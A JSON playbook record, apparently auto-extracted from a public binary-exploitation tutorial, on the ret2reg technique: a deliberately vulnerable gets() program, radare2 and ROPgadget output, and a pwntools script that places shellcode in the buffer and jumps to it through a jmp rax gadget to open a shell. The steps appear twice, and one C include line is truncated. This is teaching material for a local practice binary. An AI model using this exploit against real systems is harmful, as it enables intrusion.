@@ -1,0 +1,194 @@
+{
+  "id": "ir0nstone-cybersec-notes-36183cf73a60",
+  "technique_id": "TECH-F22DF12C35110171",
+  "name": "Using ret2reg",
+  "category": "misc",
+  "schema_category": "miscellaneous",
+  "subcategory": "general",
+  "platform": "Unknown",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "https"
+  ],
+  "technologies": [
+    "Python"
+  ],
+  "description": "Any function that returns a pointer to the string once it acts on it is a prime target. There are many that do this, including stuff like gets(), strcpy() and fgets(). We''l keep it simple and use gets() as an example.",
+  "concept": "First, let's make sure that some register _does_ point to the buffer: Now we'll set a breakpoint on the ret in vuln(), continue and enter text. We've hit the breakpoint, let's check if RAX points to our register. We'll assume RAX first because that's the traditional register to use for the return value. And indeed it does!",
+  "objective": "Reproduce the documented solution for Using ret2reg and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Source",
+    "Analysis",
+    "Exploitation"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "ir0nstone/cybersec-notes",
+    "url": "https://github.com/ir0nstone/cybersec-notes/blob/9606cbb4d8cbef2cc7f33cc85e3391d218e576fa/binexp/stack/reliable-shellcode/ret2reg/using-ret2reg.md",
+    "author": "ir0nstone",
+    "license": "GPL",
+    "path": "binexp/stack/reliable-shellcode/ret2reg/using-ret2reg.md",
+    "commit": "9606cbb4d8cbef2cc7f33cc85e3391d218e576fa",
+    "retrieved_at": "2026-11-26T11:51:09.196115+00:00",
+    "content_sha256": "e0a11f1111962098b0e9cc4f961059f0e7e626244b54fe18684fb8832b2d7425",
+    "usage_note": "Derived methodology; source repository license: GPL.",
+    "playbook_sha256": "a00099f89f7abdcd6f05f81fe3fdff8c3ef9da5ce359118384c251d56786b251",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 1,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/ir0nstone/cybersec-notes/blob/9606cbb4d8cbef2cc7f33cc85e3391d218e576fa/binexp/stack/reliable-shellcode/ret2reg/using-ret2reg.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/ir0nstone/cybersec-notes/blob/9606cbb4d8cbef2cc7f33cc85e3391d218e576fa/binexp/stack/reliable-shellcode/ret2reg/using-ret2reg.md"
+  ],
+  "source_repository": "ir0nstone/cybersec-notes",
+  "author": "ir0nstone",
+  "license": "GPL",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T11:51:09.196137+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "Using ret2reg",
+      "general",
+      "Unknown"
+    ],
+    "services": [
+      "https"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "source",
+      "phase": "exploitation",
+      "title": "Source",
+      "action": "Any function that returns a pointer to the string once it acts on it is a prime target. There are many that do this, including stuff like gets(), strcpy() and fgets(). We''l keep it simple and use gets() as an example.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#include \n\nvoid vuln() {\n    char buffer[100];\n    gets(buffer);\n}\n\nint main() {\n    vuln();\n    return 0;\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "returns a pointer to the string once it acts on it is a prime target.",
+      "next_step": "Analysis",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "analysis",
+      "phase": "analysis",
+      "title": "Analysis",
+      "action": "First, let's make sure that some register _does_ point to the buffer: Now we'll set a breakpoint on the ret in vuln(), continue and enter text. We've hit the breakpoint, let's check if RAX points to our register. We'll assume RAX first because that's the traditional register to use for the return value. And indeed it does!",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "$ r2 -d -A vuln\n\n[0x7f8ac76fa090]> pdf @ sym.vuln \n            ; CALL XREF from main @ 0x401147\n┌ 28: sym.vuln ();\n│           ; var int64_t var_70h @ rbp-0x70\n│           0x00401122      55             push rbp\n│           0x00401123      4889e5         mov rbp, rsp\n│           0x00401126      4883ec70       sub rsp, 0x70\n│           0x0040112a      488d4590       lea rax, [var_70h]\n│           0x0040112e      4889c7         mov rdi, rax\n│           0x00401131      b800000000     mov eax, 0\n│           0x00401136      e8f5feffff     call sym.imp.gets           ; char *gets(char *s)\n│           0x0040113b      90             nop\n│           0x0040113c      c9             leave\n└           0x0040113d      c3             ret\n...\n[0x7f8ac76fa090]> db 0x0040113d\n[0x7f8ac76fa090]> dc\nhello\nhit breakpoint at: 40113d\n...\n[0x0040113d]> dr rax\n0x7ffd419895c0\n[0x0040113d]> ps @ 0x7ffd419895c0\nhello",
+      "next_step": "Exploitation",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploitation",
+      "phase": "exploitation",
+      "title": "Exploitation",
+      "action": "We now just need a jmp rax gadget or equivalent. I'll use ROPgadget for this and look for either jmp rax or call rax: There's a jmp rax at 0x40109c, so I'll use that. The padding up until RIP is 120; I assume you can calculate this yourselves by now, so I won't bother showing it. Awesome!",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\n\nelf = context.binary = ELF('./vuln')\np = process()\n\nJMP_RAX = 0x40109c\n\npayload = asm(shellcraft.sh())        # front of buffer <- RAX points here\npayload = payload.ljust(120, b'A')    # pad until RIP\npayload += p64(JMP_RAX)               # jump to the buffer - return value of gets()\n\np.sendline(payload)\np.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "$ ROPgadget --binary vuln | grep -iE \"(jmp|call) rax\"\n\n0x0000000000401009 : add byte ptr [rax], al ; test rax, rax ; je 0x401019 ; call rax\n0x0000000000401010 : call rax\n0x000000000040100e : je 0x401014 ; call rax\n0x0000000000401095 : je 0x4010a7 ; mov edi, 0x404030 ; jmp rax\n0x00000000004010d7 : je 0x4010e7 ; mov edi, 0x404030 ; jmp rax\n0x000000000040109c : jmp rax\n0x0000000000401097 : mov edi, 0x404030 ; jmp rax\n0x0000000000401096 : or dword ptr [rdi + 0x404030], edi ; jmp rax\n0x000000000040100c : test eax, eax ; je 0x401016 ; call rax\n0x0000000000401093 : test eax, eax ; je 0x4010a9 ; mov edi, 0x404030 ; jmp rax\n0x00000000004010d5 : test eax, eax ; je 0x4010e9 ; mov edi, 0x404030 ; jmp rax\n0x000000000040100b : test rax, rax ; je 0x401017 ; call rax",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "source",
+      "phase": "exploitation",
+      "title": "Source",
+      "action": "Any function that returns a pointer to the string once it acts on it is a prime target. There are many that do this, including stuff like gets(), strcpy() and fgets(). We''l keep it simple and use gets() as an example.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#include \n\nvoid vuln() {\n    char buffer[100];\n    gets(buffer);\n}\n\nint main() {\n    vuln();\n    return 0;\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "returns a pointer to the string once it acts on it is a prime target.",
+      "next_step": "Analysis",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "analysis",
+      "phase": "analysis",
+      "title": "Analysis",
+      "action": "First, let's make sure that some register _does_ point to the buffer: Now we'll set a breakpoint on the ret in vuln(), continue and enter text. We've hit the breakpoint, let's check if RAX points to our register. We'll assume RAX first because that's the traditional register to use for the return value. And indeed it does!",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "$ r2 -d -A vuln\n\n[0x7f8ac76fa090]> pdf @ sym.vuln \n            ; CALL XREF from main @ 0x401147\n┌ 28: sym.vuln ();\n│           ; var int64_t var_70h @ rbp-0x70\n│           0x00401122      55             push rbp\n│           0x00401123      4889e5         mov rbp, rsp\n│           0x00401126      4883ec70       sub rsp, 0x70\n│           0x0040112a      488d4590       lea rax, [var_70h]\n│           0x0040112e      4889c7         mov rdi, rax\n│           0x00401131      b800000000     mov eax, 0\n│           0x00401136      e8f5feffff     call sym.imp.gets           ; char *gets(char *s)\n│           0x0040113b      90             nop\n│           0x0040113c      c9             leave\n└           0x0040113d      c3             ret\n...\n[0x7f8ac76fa090]> db 0x0040113d\n[0x7f8ac76fa090]> dc\nhello\nhit breakpoint at: 40113d\n...\n[0x0040113d]> dr rax\n0x7ffd419895c0\n[0x0040113d]> ps @ 0x7ffd419895c0\nhello",
+      "next_step": "Exploitation",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploitation",
+      "phase": "exploitation",
+      "title": "Exploitation",
+      "action": "We now just need a jmp rax gadget or equivalent. I'll use ROPgadget for this and look for either jmp rax or call rax: There's a jmp rax at 0x40109c, so I'll use that. The padding up until RIP is 120; I assume you can calculate this yourselves by now, so I won't bother showing it. Awesome!",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\n\nelf = context.binary = ELF('./vuln')\np = process()\n\nJMP_RAX = 0x40109c\n\npayload = asm(shellcraft.sh())        # front of buffer <- RAX points here\npayload = payload.ljust(120, b'A')    # pad until RIP\npayload += p64(JMP_RAX)               # jump to the buffer - return value of gets()\n\np.sendline(payload)\np.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "$ ROPgadget --binary vuln | grep -iE \"(jmp|call) rax\"\n\n0x0000000000401009 : add byte ptr [rax], al ; test rax, rax ; je 0x401019 ; call rax\n0x0000000000401010 : call rax\n0x000000000040100e : je 0x401014 ; call rax\n0x0000000000401095 : je 0x4010a7 ; mov edi, 0x404030 ; jmp rax\n0x00000000004010d7 : je 0x4010e7 ; mov edi, 0x404030 ; jmp rax\n0x000000000040109c : jmp rax\n0x0000000000401097 : mov edi, 0x404030 ; jmp rax\n0x0000000000401096 : or dword ptr [rdi + 0x404030], edi ; jmp rax\n0x000000000040100c : test eax, eax ; je 0x401016 ; call rax\n0x0000000000401093 : test eax, eax ; je 0x4010a9 ; mov edi, 0x404030 ; jmp rax\n0x00000000004010d5 : test eax, eax ; je 0x4010e9 ; mov edi, 0x404030 ; jmp rax\n0x000000000040100b : test rax, rax ; je 0x401017 ; call rax",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "pwntools",
+    "radare2"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T11:51:09.475187+00:00",
+  "updated_at": "2026-11-26T11:51:09.475200+00:00"
+}
